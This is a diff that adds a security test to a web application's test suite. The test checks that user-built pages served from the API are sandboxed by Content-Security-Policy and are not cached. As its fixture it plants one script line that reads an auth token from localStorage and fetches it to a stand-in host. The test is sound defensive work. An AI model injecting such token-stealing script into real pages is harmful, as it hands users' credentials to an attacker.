@@ -406,6 +406,41 @@ def test_app_contributed_builder_runs_reviewed_script_and_serves_output(
   assert output.text == "<h1>Project-owned</h1>"
 
 
+def test_built_page_opened_directly_runs_at_an_opaque_origin_and_is_not_reused(
+  client, auth, db,
+):
+  # A project member can author this page. The shell only fetches it with the
+  # owner's Bearer header, but a browser can still open the URL top-level
+  # (a link, a cached copy), so the response itself must keep its scripts
+  # away from the shell origin's storage and must never be reused without
+  # an authenticated revalidation.
+  project = _make_project(client, auth)
+  _write_file(client, auth, project, "index.html", "<h1>Hi</h1>")
+  client.post(
+    f"/api/projects/{project['id']}/artifacts", headers=auth,
+    json={"name": "Website", "builder": "website", "source": "index.html"},
+  )
+  output = _project_root(db, project["id"]) / "artifacts" / "website" / "output"
+  output.mkdir(parents=True)
+  (output / "index.html").write_text(
+    "<script>fetch('//x/?' + localStorage.getItem('token'))</script>",
+  )
+
+  served = client.get(
+    f"/api/projects/{project['id']}/artifacts/website/output/index.html",
+    headers=auth,
+  )
+
+  assert served.status_code == 200, served.text
+  directives = [
+    d.strip() for d in served.headers["content-security-policy"].split(";")
+  ]
+  assert "sandbox allow-scripts" in directives
+  assert "allow-same-origin" not in served.headers["content-security-policy"]
+  cache = {d.strip() for d in served.headers["cache-control"].split(",")}
+  assert {"private", "no-cache"} <= cache
+
+
 def _provider_project(client, auth, db, script_body):
   source = Path(os.environ["DATA_DIR"]) / "apps" / "confined"
   (source / "templates").mkdir(parents=True)
